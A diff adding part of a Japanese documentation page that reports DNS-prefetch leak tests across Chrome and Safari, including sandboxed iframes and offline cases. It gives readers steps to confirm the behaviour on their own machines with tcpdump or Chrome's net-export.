+    <li>ページ：<a href="./DNS_prefetch_test.html">DNS_prefetch_test.html</a> と同じ仕組みのページを GitHub Pages（https）に置き、ふつうのページ、sandbox の iframe の中、sandbox の中で x-dns-prefetch-control を off にしたページの 3通り</li>
+    <li>見方：Chrome は net-export、Mac は tcpdump</li>
+</ul>
+
+<figure class="figure">
+<div class="table-body">
+<table>
+    <tr><th>ブラウザー</th><th>「ページをプリロードする」</th><th>ふつうのページ</th><th>sandbox の中</th><th>sandbox の中（x-dns-prefetch-control: off）</th></tr>
+    <tr><td>Chrome 159.0.8154.59（Windows）</td><td>オン</td><td>問い合わせた</td><td>問い合わせた</td><td>問い合わせた</td></tr>
+    <tr><td>Chrome 159.0.8154.59（Windows）</td><td>オフ</td><td>問い合わせない</td><td>問い合わせない</td><td>問い合わせない</td></tr>
+    <tr><td>Chrome（Mac）</td><td>オン</td><td>問い合わせた</td><td>問い合わせた</td><td>問い合わせた</td></tr>
+    <tr><td>Chrome（Mac）</td><td>オフ</td><td>問い合わせない</td><td>問い合わせない</td><td>問い合わせない</td></tr>
+    <tr><td>Safari（Mac、プライベート ウィンドウ）</td><td>設定が無い</td><td>問い合わせた</td><td>問い合わせた</td><td>問い合わせた</td></tr>
+</table>
+</div>
+<figcaption class="caption">表: DNS プリフェッチを試した結果</figcaption>
+</figure>
+
+<ul>
+    <li>問い合わせたのは、link rel="dns-prefetch" のホスト名だけです。HTML に書いたものも、スクリプトで足したものも含みます。ふつうのリンク（a 要素）のホスト名は、どのブラウザーでも問い合わせませんでした。</li>
+    <li>問い合わせは、ページを開いた直後に出ました。HTML に書いたホスト名とスクリプトで足したホスト名の間は、Windows の Chrome で 1ミリ秒、Mac の Safari で 0.2ミリ秒でした。</li>
+    <li>Mac の Safari では、ターミナルで <code>defaults write com.apple.Safari WebKitDNSPrefetchingEnabled -bool false</code> を設定しても止まりませんでした。この設定は古い Safari 向けのものです。</li>
+    <li>iPhone の Safari は試していません。2025年の WebKit の変更で、iOS でも link rel="dns-prefetch" を扱うようになったので、DNS プリフェッチが起きると考えています<span class="tag">推測</span>。iPhone には止める設定がありません。</li>
+    <li>iCloud プライベートリレーは、DNS の問い合わせを暗号化して中継しますが、ホスト名は最終的に相手の権威 DNS サーバーに届くと考えています<span class="tag">推測</span>。漏れを止める対策にはなりません。</li>
+    <li>結果が変わりうる条件：ブラウザーの版、OS の版、会社などの管理者が設定したポリシー</li>
+</ul>
+
+<h4 id="results-offline">ネットワークを切ったとき</h4>
+
+<p>Mac の Safari で、<a href="./DNS_prefetch_offline_test.html">DNS_prefetch_offline_test.html</a> を使い、tcpdump で DNS の問い合わせを見ました<span class="tag">試した</span>。</p>
+
+<ul>
+    <li>Wi-Fi を切っている間に dns-prefetch の link を 3つ足し、タブを閉じてから Wi-Fi をつないで 1分待っても、そのホスト名の問い合わせは出ませんでした。切っている間に求めた DNS プリフェッチは、後で出し直されません。</li>
+    <li>タブを開いたまま、つながったとき（online イベント）に link を足した場合も、問い合わせは出ませんでした。つながった直後は、まだホスト名を引けないためと考えています<span class="tag">推測</span>。ただし、アプリが数秒待ってから足せば出るはずなので<span class="tag">推測</span>、タブは必ず閉じてからつなぎます。</li>
+    <li>最後に、つながった状態で link を足すと問い合わせが出たので、tcpdump で問い合わせが見えていたことも確かめています。</li>
+    <li>iPhone では、この手順でアプリが動くことを試しました。iPhone の DNS の問い合わせは見ていませんが、同じ WebKit の Mac の Safari と同じと考えています<span class="tag">推測</span>。</li>
+    <li>結果が変わりうる条件：Safari、macOS、iOS の版</li>
+</ul>
+
+<h2 id="check">自分の環境を確かめる</h2>
+
+<p>自分の環境で確かめたい人向けの手順です。sudo や tcpdump を使うので、慣れていなければ飛ばしてかまいません。使うブラウザーとプロファイルで、DNS プリフェッチが起きるかを確かめます。<a href="./DNS_prefetch_test.html">DNS_prefetch_test.html</a> は、Sandbako と同じ CSP の下で、static-link.dnstest.example.com と script-link.dnstest.example.com の DNS プリフェッチを求めるページです。どちらも存在しないホスト名なので、つながる先はありません。sandbox の中でも DNS プリフェッチは止まらないと分かったので（<a href="#results-prefetch">DNS プリフェッチを試した結果の表</a>）、ふつうのページで起きなければ、sandbox の中でも起きません。</p>
+
+<h3 id="check-page">試験のページを置く</h3>
+
+<p>試験のページは、作者のサイトではなく、自分で用意した https のサーバーか、自分の GitHub Pages に置いて開きます。知らない人のサイトのページは、中身が変わっているかもしれないからです。</p>
+
+<ol>
+    <li>Sandbako のリポジトリから DNS_prefetch_test.html を手に入れ、ファイル全体の SHA-256 が、リリースの説明に載った値と一致することを確かめる。
+<pre><code>shasum -a 256  ./DNS_prefetch_test.html  #// macOS。Linux は sha256sum、Windows は certutil -hashfile __File__ SHA256</code></pre>
+    </li>
+    <li>自分の https のサーバーか GitHub Pages に置き、URL をメモする（例: https://__UserName__.github.io/__RepositoryName__/DNS_prefetch_test.html）。</li>
+</ol>
+
+<h3 id="check-tcpdump">macOS と Linux で確かめる（tcpdump）</h3>
+
+<p>tcpdump は、どのアプリが出したかに関係なく、端末から出る DNS の問い合わせ（UDP の 53番）を見ます。ふつうの DNS の問い合わせは暗号化されないので、ホスト名がそのまま見えます。</p>
+
+<ol>
+    <li>キャッシュを消す。Chrome と macOS は、「ホスト名が見つからない」という答えもしばらくキャッシュします。そのため、消さないと、DNS プリフェッチが起きても問い合わせが出ず、止まったと見誤ることがあります。
+        <ul>
+            <li>Chrome：確かめるプロファイルのウィンドウで chrome://net-internals/#dns を開き、「Clear host cache」を押す。</li>
+            <li>macOS：ターミナルで次のコマンドを実行する。
+<pre><code>sudo dscacheutil -flushcache;  sudo killall -HUP mDNSResponder</code></pre>
+            </li>
+        </ul>
+    </li>
+    <li>ターミナルで tcpdump を実行したままにする。<span class="ref" data-ref="grep">grep  dnstest</span> で、試験のホスト名を含む行だけを出します。
+<pre><code>sudo tcpdump -n -l -i any 'udp port 53'  |  <span class="ref-target" data-ref="grep">grep  dnstest</span></code></pre>
+    </li>
+    <li>確かめるブラウザーとプロファイルで、メモした試験のページの URL を開き、数秒待つ。</li>
+    <li>ターミナルに static-link.dnstest.example.com や script-link.dnstest.example.com が出たら、DNS プリフェッチが起きています。出なければ起きていません。Ctrl + C で tcpdump を止める。</li>
+    <li>出なかったときは、DNS プリフェッチが起きるはずの環境（Chrome で「ページをプリロードする」をオンにしたプロファイル。確かめた後はオフに戻す）でも手順 1〜4 を行い、ホスト名が出ることを確かめる。手順やキャッシュのせいで見えていないだけ、という見誤りを避けるためです。</li>
+</ol>
+
+<ul>
+    <li>tcpdump に何も出ない環境：DNS の問い合わせが暗号化されていると見えません（DNS over HTTPS を使う設定、暗号化 DNS のプロファイル、iCloud プライベートリレーなど）。そのときは、それらをオフにしてから試します。</li>
+    <li>行には端末とルーターの IP アドレス（例: 192.168.x.x）が入るので、公開するときは伏せてください。</li>
+</ul>
+
+<h3 id="check-net-export">Windows で確かめる（Chrome の net-export）</h3>
+
+<ol>
+    <li>確かめるプロファイルのウィンドウで chrome://net-internals/#dns を開き、「Clear host cache」を押す。</li>
+    <li>chrome://net-export を開き、「Strip private information」を選んで「Start Logging to Disk」を押す。</li>
+    <li>メモした試験のページの URL を開き、数秒待つ。ほかのサイトは開かない。</li>
+    <li>net-export のタブに戻って「Stop Logging」を押す。</li>
+    <li>保存したログの中で dnstest を検索する。Git Bash などで grep を使う場合は次のとおり。
+<pre><code>grep -o '"hostname":"[a-z-]*\.dnstest\.example\.com"'  "c:/Users/__UserName__/Downloads/chrome-net-export-log.json"  |  sort -u  #// ログを保存した場所に置き換える</code></pre>
+    </li>
+    <li>ホスト名が出たら、DNS プリフェッチが起きています。出なかったときは、tcpdump の手順 5 と同じく、DNS プリフェッチが起きるはずの環境でもホスト名が出ることを確かめる。</li>
+</ol>
+
+<ul>
+    <li>ログには、記録中に開いたほかのサイトのホスト名や通信の情報も残ります。ログのファイルは人に渡さず、渡すときは上の grep の出力だけにしてください。</li>
+</ul>
+
+<h2 id="tags">確認の区分について</h2>
+
+<p>本文の内容をどこで確認したかを、小さいタグで示しています。タグが無い内容は、ブラウザーの画面の表示や、一般に知られている仕組みによるものです。</p>
+
+<ul>
+    <li><span class="tag">試した</span>：実際に動かして確かめた内容です。試した条件と、結果が変わりうる条件を、近くに書いています。</li>
+    <li><span class="tag">ドキュメント</span>：ブラウザーや OS の作者の資料で確かめた内容です。タグを押すと、その資料を開きます。資料の一覧は、下の「参照したドキュメント」にあります。</li>
+    <li><span class="tag">推測</span>：確かめていない内容です。分かっていることからの推測です。</li>
+</ul>
+
+<h3 id="documents">参照したドキュメント</h3>
+
+<p>2026-12-24 に内容を確かめました。資料は、後で書き換えられることがあります。</p>
+
+<ul>
+    <li>Chrome の拡張機能が手元のファイルを読むには、使う人の許可が要ること: <a href="https://developer.chrome.com/docs/extensions/develop/concepts/match-patterns">Match patterns（Chrome for Developers、英語）</a></li>
+    <li>Chrome の拡張機能の「サイトへのアクセス」の選択肢: <a href="https://support.google.com/chrome_webstore/answer/2664769?hl=ja">拡張機能をインストールして管理する（Chrome ウェブストア ヘルプ）</a></li>
+    <li>Safari の拡張機能の、Web サイトごとの許可: <a href="https://developer.apple.com/documentation/safariservices/managing-safari-web-extension-permissions">Managing Safari web extension permissions（Apple Developer、英語）</a></li>
+    <li>iPhone の Safari の拡張機能の設定: <a href="https://support.apple.com/ja-jp/guide/iphone/iphab0432bf6/ios">iPhone ユーザガイドの、Safari の機能拡張のページ（Apple サポート）</a></li>
+    <li>iPhone の Safari のプロファイル: <a href="https://support.apple.com/ja-jp/guide/iphone/iphd27a9ff22/ios">iPhoneでSafariプロファイルを複数作成する（Apple サポート）</a></li>
+    <li>Windows のクリップボードの履歴と、その消し方: <a href="https://support.microsoft.com/ja-JP/Windows/Apps/using-the-clipboard">クリップボードの使用（Microsoft サポート）</a>。2026-12-26 に内容を確かめました</li>
+</ul>
+
+</div>
+
+<script>
+"use strict";
+
+main();
+
+function  main() {
+    // 本文と図・コードの対応する文字列の強調と、はみ出す要素の縮小を始める
+    // Starts highlighting matching strings between the text and the figure or code, and shrinking overflowing elements
+    addSvgReferenceBackgrounds();
+    startReferenceHighlighting();
+    shrinkOverflowingElements();
+    window.addEventListener("resize", shrinkOverflowingElements);
+}
+
+function  addSvgReferenceBackgrounds() {
+    // 図の中の対応する文字列（tspan）の後ろに、強調の背景にする rect を置く（SVG の文字には背景が無いため）
+    // Puts a rect behind each matching string (tspan) in the figure to use as the highlight background (SVG text has no background)
+    for (const  tspan of document.querySelectorAll("svg .ref-target")) {
+        const  box = tspan.getBBox();
+        const  rect = document.createElementNS("http://www.w3.org/2000/svg", "rect");
+        rect.setAttribute("class", "ref-svg-background");
+        rect.setAttribute("data-ref", tspan.dataset.ref);
+        rect.setAttribute("x", box.x - 2);
+        rect.setAttribute("y", box.y - 1);
+        rect.setAttribute("width", box.width + 4);
+        rect.setAttribute("height", box.height + 2);
+        rect.setAttribute("rx", 3);
+        const  text = tspan.closest("text");
+        text.parentNode.insertBefore(rect, text);
+    }
+}
+
+function  startReferenceHighlighting() {
+    // マウスを乗せたとき（hovered）と、タップしたとき（pinned、トグル）に、同じ data-ref の文字列をすべて強調する。
+    // ページのどこかをタップすると、タップの強調をやめる。本文の文字列の下線は、最初と、どれかを強調している間だけ出す
+    // Highlights all strings with the same data-ref on mouse hover (hovered) and on tap (pinned, toggled).
+    // Tapping anywhere on the page ends the tap highlight. Underlines on text strings appear at first and while any string is highlighted
+    let  hoveredKey = null;
+    let  pinnedKey = null;
+    document.body.classList.add("refs-underlined");
+    const  update = () => {
+        for (const  element of document.querySelectorAll("[data-ref]")) {
+            element.classList.toggle("hovered", element.dataset.ref === hoveredKey  &&  hoveredKey !== pinnedKey);
+            element.classList.toggle("pinned", element.dataset.ref === pinnedKey);
+        }
+        document.body.classList.toggle("refs-underlined", hoveredKey !== null  ||  pinnedKey !== null);
+    };
+    for (const  element of document.querySelectorAll(".ref, .ref-target")) {
+        element.addEventListener("pointerenter", (event) => {
+            if (event.pointerType !== "mouse") {
+                return;
+            }
+            hoveredKey = element.dataset.ref;
+            update();
+        });
+        element.addEventListener("pointerleave", (event) => {
+            if (event.pointerType !== "mouse") {
+                return;
+            }
+            hoveredKey = null;
+            update();
+        });
+    }
+    document.addEventListener("click", (event) => {
+        const  target = event.target.closest(".ref, .ref-target");
+        if (target === null) {
+            pinnedKey = null;
+        } else if (pinnedKey === target.dataset.ref) {
+            pinnedKey = null;
+        } else {
+            pinnedKey = target.dataset.ref;
+        }
+        update();
+    });
+}
+
+function  shrinkOverflowingElements() {
+    // 折り返せない要素（コードと表）が画面からはみ出すときは、文字を 33% まで小さくする。それでもはみ出す分は、横にスクロールする
+    // When elements that cannot wrap (code and tables) overflow the screen, shrinks their text down to 33%. What still overflows scrolls horizontally
+    for (const  element of document.querySelectorAll(".page pre, .table-body table")) {
+        element.style.fontSize = "";
+        const  container = element.closest(".table-body")  ||  element;
+        const  available = container.clientWidth;
+        const  needed = element.scrollWidth;
+        if (needed <= available) {
+            continue;
+        }
+        const  baseSize = parseFloat(getComputedStyle(element).fontSize);
+        const  scale = Math.max(0.33, available / needed);
+
+        element.style.fontSize = (baseSize * scale) + "px";
+    }
+}
+</script>
+</body>
+</html>
